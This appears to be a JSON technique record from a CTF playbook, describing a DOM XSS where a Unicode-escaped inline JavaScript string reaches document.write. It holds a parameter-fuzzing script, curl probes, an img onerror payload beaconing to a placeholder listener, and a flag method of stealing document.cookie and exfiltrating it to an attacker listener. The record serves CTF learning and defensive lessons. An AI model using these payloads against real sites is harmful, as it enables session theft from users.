@@ -1,0 +1,341 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "http_response",
+      "description": "Response body showing the parameter inside an inline JS string with Unicode/JSON escaping",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "source_analysis",
+      "description": "Code path showing the decoded variable reaching document.write/innerHTML without HTML encoding",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "browser_execution",
+      "description": "Callback or console observation proving the injected HTML executed in the target origin",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 3,
+    "max_minutes": 15,
+    "notes": "Single-solve estimate for a clear query reflection and a known inline HTML sink."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "learned-technique-unicode-escaped-js-string-reflection-into-document-write-dom",
+  "technique_id": "TECH-46D24F802E7A70FC",
+  "name": "Unicode-escaped JS string reflection to document.write DOM XSS",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "xss",
+  "platform": "Generic web CTF (validated on PwnBox Be Right Back)",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "JavaScript",
+    "HTML",
+    "DOM"
+  ],
+  "description": "A server reflects a parameter into an inline JavaScript string using JSON-style Unicode escapes (for example \\u003C, \\u003E, \\u0027, \\u0022, \\u0026). The script stays syntactically intact and direct quote breakout fails, but JavaScript decodes those escapes at runtime. If the decoded value later reaches an HTML sink such as document.write or innerHTML without HTML encoding, it becomes DOM XSS.",
+  "concept": "Turn a Unicode-escaped inline JavaScript string reflection into script execution through a downstream DOM HTML sink.",
+  "objective": "Turn a Unicode-escaped inline JavaScript string reflection into script execution through a downstream DOM HTML sink.",
+  "prerequisites": [],
+  "indicators": [
+    "query parameter reflected inside an inline JavaScript string with \\uXXXX or backslash escapes",
+    "the reflected variable is assigned to an object property and later concatenated into document.write or innerHTML",
+    "server escaping blocks quote breakout from the JS string but not runtime HTML injection"
+  ],
+  "flag_method": {
+    "method": "Use the DOM XSS to read document.cookie or call same-origin privileged endpoints from the victim browser, then exfiltrate to an attacker listener.",
+    "location": "Victim browser session for the vulnerable origin",
+    "format": "PREFIX{placeholder_value}"
+  },
+  "lessons_learned": [
+    "Unicode-escaped JavaScript string reflection is not safe if the decoded value later reaches document.write or innerHTML.",
+    "Server-side JSON_HEX escaping protects the JavaScript string literal but not a downstream HTML sink.",
+    "Always verify the runtime decoded value and trace it to every sink instead of stopping at the raw HTML source."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter",
+    "license": "project MIT",
+    "retrieved_at": "2026-12-19"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter",
+  "license": "project MIT",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated on an authorized PwnBox Be Right Back instance: the msg query parameter was reflected with \\u003C/\\u003E/\\u0027 escapes into an inline JS variable, then passed to document.write; the payload executed in the target origin inside the report bot browser. Raw flag value redacted.",
+    "evidence": "Challenge evidence contains the reflected response, sink analysis and listener request from the victim browser; no live flag is stored here.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-19T18:34:00.724878+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated on an authorized PwnBox Be Right Back instance: the msg query parameter was reflected with \\u003C/\\u003E/\\u0027 escapes into an inline JS variable, then passed to document.write; the payload executed in the target origin inside the report bot browser. Raw flag value redacted. Challenge evidence contains the reflected response, sink analysis and listener request from the victim browser; no live flag is stored here.",
+  "when": {
+    "signals": [
+      "catch-all 404 page reflects a query parameter inside var name = '...'",
+      "server emits \\u003C/\\u003E/\\u0027 for angle brackets and quotes",
+      "decoded string is passed to document.write or innerHTML without HTML escaping"
+    ],
+    "services": [],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "find-reflected-parameter",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find the reflected query parameter",
+      "action": "Fuzz likely parameter names with a unique alphanumeric marker and compare response bodies against the baseline. Look for parameters that change the page or reflect the marker.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "python3 - <<'PY'\nimport requests, hashlib\nbase='https://TARGET/'\nbase_body=requests.get(base).content\nfor p in ['msg','message','url','err','err_url','next','q']:\n    r=requests.get(base, params={p:'MARKxQ7'})\n    if r.content != base_body or 'MARKxQ7' in r.text:\n        print(p, len(r.content), 'MARK' in r.text)\nPY",
+      "language": "python",
+      "tool": "",
+      "expected": "One parameter (for example msg) changes the response and its marker appears in the page source.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Expand the parameter list with application-specific names and inspect reflected values in HTML/JS contexts.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "classify-escaping",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Classify the escaping context and runtime decoding",
+      "action": "Send single quote, double quote, backslash, slash, angle brackets and ampersand in the parameter. Compare the raw response with what the JavaScript engine produces at runtime.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'https://TARGET/?msg=%27%22%5C%2F%3C%3E%26'",
+      "commands": [
+        {
+          "shell": "curl -sS 'https://TARGET/?msg=%27%22%5C%2F%3C%3E%26'",
+          "description": "",
+          "expected": "Source shows JSON-style escapes such as \\u0027 and \\u003C, so the JS string cannot be broken directly; the runtime string value nevertheless decodes to literal quote and angle-bracket characters."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Source shows JSON-style escapes such as \\u0027 and \\u003C, so the JS string cannot be broken directly; the runtime string value nevertheless decodes to literal quote and angle-bracket characters.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If characters are stripped or HTML-encoded, check whether the encoded form is decoded again before reaching another context.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trace-to-html-sink",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Trace the decoded value to an HTML sink",
+      "action": "Read the inline script and follow the reflected variable. Confirm whether it is passed to document.write, innerHTML, insertAdjacentHTML, or another HTML parser sink without a second escaping step.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'https://TARGET/?msg=MARKxQ7' | sed -n '/var englishMessage1/,+10p'",
+      "commands": [
+        {
+          "shell": "curl -sS 'https://TARGET/?msg=MARKxQ7' | sed -n '/var englishMessage1/,+10p'",
+          "description": "",
+          "expected": "The decoded string flows into document.write('<p>' + value + '</p>') or an equivalent raw HTML sink."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The decoded string flows into document.write('<p>' + value + '</p>') or an equivalent raw HTML sink.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use browser devtools or a local copy of the page and instrument the sink to observe the runtime string and assigned property.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "verify-dom-xss",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Verify execution with an HTML payload",
+      "action": "Submit an HTML tag or script payload in the parameter and confirm it is parsed as HTML after the JavaScript runtime decodes the escapes. Use a callback beacon or console side effect as proof.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "msg=<img src=x onerror=\"new Image().src='https://LISTENER/cb?id=domxss'\">",
+      "language": "python",
+      "tool": "",
+      "expected": "The browser parses the injected markup in the target origin and the callback request is observed.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If top-level navigation redirects away, execute the same URL inside an iframe on an attacker page so window != window.top.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "find-reflected-parameter",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Find the reflected query parameter",
+      "action": "Fuzz likely parameter names with a unique alphanumeric marker and compare response bodies against the baseline. Look for parameters that change the page or reflect the marker.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "python3 - <<'PY'\nimport requests, hashlib\nbase='https://TARGET/'\nbase_body=requests.get(base).content\nfor p in ['msg','message','url','err','err_url','next','q']:\n    r=requests.get(base, params={p:'MARKxQ7'})\n    if r.content != base_body or 'MARKxQ7' in r.text:\n        print(p, len(r.content), 'MARK' in r.text)\nPY",
+      "language": "python",
+      "tool": "",
+      "expected": "One parameter (for example msg) changes the response and its marker appears in the page source.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Expand the parameter list with application-specific names and inspect reflected values in HTML/JS contexts.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "classify-escaping",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Classify the escaping context and runtime decoding",
+      "action": "Send single quote, double quote, backslash, slash, angle brackets and ampersand in the parameter. Compare the raw response with what the JavaScript engine produces at runtime.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'https://TARGET/?msg=%27%22%5C%2F%3C%3E%26'",
+      "commands": [
+        {
+          "shell": "curl -sS 'https://TARGET/?msg=%27%22%5C%2F%3C%3E%26'",
+          "description": "",
+          "expected": "Source shows JSON-style escapes such as \\u0027 and \\u003C, so the JS string cannot be broken directly; the runtime string value nevertheless decodes to literal quote and angle-bracket characters."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Source shows JSON-style escapes such as \\u0027 and \\u003C, so the JS string cannot be broken directly; the runtime string value nevertheless decodes to literal quote and angle-bracket characters.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If characters are stripped or HTML-encoded, check whether the encoded form is decoded again before reaching another context.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "trace-to-html-sink",
+      "order": 3,
+      "phase": "analysis",
+      "title": "Trace the decoded value to an HTML sink",
+      "action": "Read the inline script and follow the reflected variable. Confirm whether it is passed to document.write, innerHTML, insertAdjacentHTML, or another HTML parser sink without a second escaping step.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -sS 'https://TARGET/?msg=MARKxQ7' | sed -n '/var englishMessage1/,+10p'",
+      "commands": [
+        {
+          "shell": "curl -sS 'https://TARGET/?msg=MARKxQ7' | sed -n '/var englishMessage1/,+10p'",
+          "description": "",
+          "expected": "The decoded string flows into document.write('<p>' + value + '</p>') or an equivalent raw HTML sink."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The decoded string flows into document.write('<p>' + value + '</p>') or an equivalent raw HTML sink.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use browser devtools or a local copy of the page and instrument the sink to observe the runtime string and assigned property.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "verify-dom-xss",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Verify execution with an HTML payload",
+      "action": "Submit an HTML tag or script payload in the parameter and confirm it is parsed as HTML after the JavaScript runtime decodes the escapes. Use a callback beacon or console side effect as proof.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "msg=<img src=x onerror=\"new Image().src='https://LISTENER/cb?id=domxss'\">",
+      "language": "python",
+      "tool": "",
+      "expected": "The browser parses the injected markup in the target origin and the callback request is observed.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If top-level navigation redirects away, execute the same URL inside an iframe on an attacker page so window != window.top.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python3 requests",
+    "Playwright/Chromium"
+  ],
+  "playbook_type": "technique",
+  "success_count": 1,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-19T18:32:48.867391+00:00",
+  "updated_at": "2026-12-19T18:34:07.695744+00:00"
+}
